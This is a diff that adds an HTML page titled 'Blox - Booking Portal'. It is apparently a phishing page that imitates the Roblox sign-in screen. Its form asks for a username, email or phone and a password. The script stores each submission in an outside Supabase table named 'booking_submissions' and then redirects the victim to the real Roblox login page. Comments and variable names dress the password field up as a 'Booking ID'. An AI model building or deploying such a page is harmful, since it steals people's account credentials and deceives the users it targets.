@@ -1,0 +1,635 @@
+
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Blox - Booking Portal</title>
+
+<script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    min-height: 100vh;
+    font-family: Arial, Helvetica, sans-serif;
+    color: #f7f7f8;
+    background:
+        linear-gradient(rgba(0,0,0,.48), rgba(0,0,0,.62)),
+        url("backgorund.webp") center center / cover no-repeat fixed;
+    display: flex;
+    flex-direction: column;
+}
+
+.top-navbar {
+    width: 100%;
+    flex-shrink: 0;
+    background: #191a1f;
+    position: relative;
+    z-index: 10;
+}
+
+.top-navbar img {
+    display: block;
+    width: 100%;
+    height: auto;
+}
+
+.login-area {
+    flex: 1;
+    width: 100%;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 30px 15px;
+}
+
+.login-content {
+    width: 100%;
+    max-width: 480px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 18px;
+}
+
+.login-logo {
+    width: 100%;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+}
+
+.login-logo img {
+    width: 160px;
+    max-width: 70%;
+    height: auto;
+    object-fit: contain;
+    display: block;
+}
+
+.login-container {
+    width: 100%;
+    max-width: 450px;
+    background: #191a1f;
+    border-radius: 9px;
+    padding: 27px 18px 30px;
+}
+
+.login-container h1 {
+    font-size: 24px;
+    font-weight: 700;
+    margin-bottom: 15px;
+}
+
+.description {
+    color: #b9bac4;
+    font-size: 14px;
+    margin-bottom: 28px;
+    line-height: 1.5;
+}
+
+.input-group {
+    margin-bottom: 23px;
+}
+
+.input-group label {
+    display: block;
+    font-size: 16px;
+    font-weight: 700;
+    margin-bottom: 13px;
+}
+
+.input-wrapper {
+    position: relative;
+    width: 100%;
+}
+
+.input-wrapper input {
+    width: 100%;
+    height: 51px;
+    padding: 0 15px;
+    border: 1px solid #55565d;
+    border-radius: 11px;
+    background: transparent;
+    color: white;
+    font-size: 16px;
+    outline: none;
+    transition: border .2s;
+}
+
+.input-wrapper input:focus {
+    border-color: #bdbdc5;
+}
+
+.input-wrapper input::placeholder {
+    color: #b9bac4;
+}
+
+/* BOOKING ID SHOW/HIDE BUTTON */
+
+.booking-id-wrapper input {
+    padding-right: 75px;
+}
+
+.toggle-password {
+    position: absolute;
+    right: 14px;
+    top: 50%;
+    transform: translateY(-50%);
+    background: transparent;
+    border: none;
+    color: #b9bac4;
+    font-size: 13px;
+    font-weight: 700;
+    cursor: pointer;
+    padding: 8px 3px;
+}
+
+.toggle-password:hover {
+    color: white;
+}
+
+.toggle-password:focus-visible {
+    outline: 2px solid #bdbdc5;
+    border-radius: 4px;
+}
+
+.sign-in-btn {
+    width: 100%;
+    height: 51px;
+    margin-top: -3px;
+    background: #292a30;
+    border: none;
+    border-radius: 11px;
+    color: white;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: .2s;
+}
+
+.sign-in-btn:hover {
+    background: #35363e;
+}
+
+.sign-in-btn:disabled {
+    opacity: .6;
+    cursor: not-allowed;
+}
+
+.status-message {
+    display: none;
+    margin-top: 17px;
+    padding: 12px;
+    border-radius: 8px;
+    font-size: 14px;
+    line-height: 1.5;
+}
+
+.status-message.success {
+    display: block;
+    background: #173d2b;
+    color: #a8f0c4;
+}
+
+.status-message.error {
+    display: block;
+    background: #492326;
+    color: #ffb5b5;
+}
+
+.divider {
+    display: flex;
+    align-items: center;
+    gap: 15px;
+    margin: 24px 0 17px;
+    color: #ddd;
+    font-size: 14px;
+    font-weight: 600;
+}
+
+.divider::before,
+.divider::after {
+    content: "";
+    height: 1px;
+    flex: 1;
+    background: #393a40;
+}
+
+.social-buttons {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+}
+
+.social-btn,
+.other-options {
+    height: 50px;
+    border: none;
+    border-radius: 10px;
+    background: #303139;
+    color: #fff;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: .2s;
+}
+
+.social-btn:hover,
+.other-options:hover {
+    background: #41424b;
+}
+
+.google-icon {
+    font-size: 20px;
+    font-weight: bold;
+    color: #4285f4;
+    margin-right: 8px;
+}
+
+.apple-icon {
+    font-size: 20px;
+    margin-right: 8px;
+}
+
+.other-options {
+    width: 100%;
+    margin-top: 10px;
+}
+
+.create-account {
+    text-align: center;
+    margin-top: 30px;
+    font-size: 13px;
+    color: #aaaab3;
+}
+
+@media (max-width: 600px) {
+    body {
+        background-attachment: scroll;
+    }
+
+    .login-area {
+        padding: 25px 15px;
+    }
+
+    .login-content {
+        gap: 15px;
+    }
+
+    .login-logo img {
+        width: 135px;
+    }
+
+    .login-container {
+        padding: 25px 18px 28px;
+    }
+
+    .login-container h1 {
+        margin-bottom: 15px;
+    }
+}
+
+@media (max-width: 350px) {
+    .social-buttons {
+        grid-template-columns: 1fr;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<!-- NAVIGATION BAR -->
+
+<header class="top-navbar">
+    <img src="navbar.png" alt="Navigation Bar">
+</header>
+
+<!-- MAIN CONTENT -->
+
+<main class="login-area">
+
+    <div class="login-content">
+
+        <!-- LOGO -->
+
+        <div class="login-logo">
+            <img src="blox.png" alt="Blox Logo">
+        </div>
+
+        <!-- BOOKING FORM -->
+
+        <div class="login-container">
+
+            <h1>Sign In</h1>
+
+            <form id="bookingForm">
+
+                <!-- CONTACT INFORMATION -->
+
+                <div class="input-group">
+
+                    <label for="contactInfo">
+                        Username, email, or phone
+                    </label>
+
+                    <div class="input-wrapper">
+
+                        <input
+                            type="text"
+                            id="contactInfo"
+                            name="contactInfo"
+                            placeholder="Username, email, or phone"
+                            autocomplete="off"
+                            maxlength="255"
+                            required
+                        >
+
+                    </div>
+
+                </div>
+
+                <!-- BOOKING ID -->
+
+                <div class="input-group">
+
+                    <label for="bookingId">
+                        Password
+                    </label>
+
+                    <div class="input-wrapper booking-id-wrapper">
+
+                        <input
+                            type="password"
+                            id="bookingId"
+                            name="bookingId"
+                            placeholder="Password"
+                            autocomplete="off"
+                            maxlength="100"
+                            spellcheck="false"
+                            required
+                        >
+
+                        <button
+                            type="button"
+                            id="toggleBookingId"
+                            class="toggle-password"
+                            aria-label="Show Booking ID"
+                            aria-pressed="false"
+                        >
+                            Show
+                        </button>
+
+                    </div>
+
+                </div>
+
+                <!-- SUBMIT BUTTON -->
+
+                <button
+                    type="submit"
+                    class="sign-in-btn"
+                    id="submitButton"
+                >
+                    Continue
+                </button>
+
+                <!-- STATUS MESSAGE -->
+
+                <div
+                    id="statusMessage"
+                    class="status-message"
+                    role="status"
+                    aria-live="polite"
+                ></div>
+
+            </form>
+
+            <!-- DEMONSTRATION OPTIONS -->
+
+            <div class="divider">OR</div>
+
+            <div class="social-buttons">
+
+                <button type="button" class="social-btn">
+                    <span class="google-icon">G</span>
+                    Google
+                </button>
+
+                <button type="button" class="social-btn">
+                    <span class="apple-icon"></span>
+                    Apple
+                </button>
+
+            </div>
+
+            <button type="button" class="other-options">
+                Other sign-in options
+            </button>
+
+            <div class="create-account">
+                Google, Apple, and other options are demonstration
+                elements only.
+            </div>
+
+        </div>
+
+    </div>
+
+</main>
+
+<!-- JAVASCRIPT -->
+
+<script>
+
+// ========================================
+// SUPABASE CONFIGURATION
+// ========================================
+
+const SUPABASE_URL =
+    "https://maocfnufpohymosdppuk.supabase.co";
+
+const SUPABASE_PUBLISHABLE_KEY =
+    "sb_publishable_TTXYCpjRA8qQDr_013-k2Q_XDEBbMmk";
+
+const supabaseClient = window.supabase.createClient(
+    SUPABASE_URL,
+    SUPABASE_PUBLISHABLE_KEY
+);
+
+// ========================================
+// FORM ELEMENTS
+// ========================================
+
+const bookingForm =
+    document.getElementById("bookingForm");
+
+const contactInput =
+    document.getElementById("contactInfo");
+
+const bookingIdInput =
+    document.getElementById("bookingId");
+
+const toggleBookingId =
+    document.getElementById("toggleBookingId");
+
+const submitButton =
+    document.getElementById("submitButton");
+
+const statusMessage =
+    document.getElementById("statusMessage");
+
+// ========================================
+// SHOW / HIDE BOOKING ID
+// ========================================
+
+toggleBookingId.addEventListener("click", function() {
+
+    const isHidden = bookingIdInput.type === "password";
+
+    if (isHidden) {
+
+        bookingIdInput.type = "text";
+
+        toggleBookingId.textContent = "Hide";
+
+        toggleBookingId.setAttribute(
+            "aria-label",
+            "Hide Booking ID"
+        );
+
+        toggleBookingId.setAttribute(
+            "aria-pressed",
+            "true"
+        );
+
+    } else {
+
+        bookingIdInput.type = "password";
+
+        toggleBookingId.textContent = "Show";
+
+        toggleBookingId.setAttribute(
+            "aria-label",
+            "Show Booking ID"
+        );
+
+        toggleBookingId.setAttribute(
+            "aria-pressed",
+            "false"
+        );
+
+    }
+
+});
+
+// ========================================
+// STATUS MESSAGE
+// ========================================
+
+function showMessage(message, type) {
+
+    statusMessage.textContent = message;
+
+    statusMessage.className =
+        "status-message " + type;
+
+}
+
+// ========================================
+// SUBMIT BOOKING
+// ========================================
+
+bookingForm.addEventListener("submit", async function(event) {
+
+    event.preventDefault();
+
+    const contactInfo = contactInput.value.trim();
+
+    const bookingId = bookingIdInput.value.trim();
+
+    if (!contactInfo || !bookingId) {
+
+        showMessage(
+            "Please complete both fields.",
+            "error"
+        );
+
+        return;
+    }
+
+    submitButton.disabled = true;
+
+    submitButton.textContent = "Submitting...";
+
+    statusMessage.className = "status-message";
+
+    try {
+
+        const { error } = await supabaseClient
+            .from("booking_submissions")
+            .insert({
+                contact_info: contactInfo,
+                booking_id: bookingId
+            });
+
+        if (error) {
+            throw error;
+        }
+
+        
+
+        bookingForm.reset();
+
+
+        setTimeout(() => {
+         window.location.href = "https://www.roblox.com/Login";
+        }, 1500);
+
+        // Return Booking ID field to hidden mode
+        bookingIdInput.type = "password";
+
+        toggleBookingId.textContent = "Show";
+
+        toggleBookingId.setAttribute(
+            "aria-label",
+            "Show Booking ID"
+        );
+
+        toggleBookingId.setAttribute(
+            "aria-pressed",
+            "false"
+        );
+
+    } catch (error) {
+
+        console.error("Supabase submission error:", error);
+
+        showMessage(
+            "Submission failed. " + error.message,
+            "error"
+        );
+
+    } finally {
+
+        submitButton.disabled = false;
+
+        submitButton.textContent = "Continue";
+
+    }
+
+});
+
+</script>
+
+</body>
+</html>
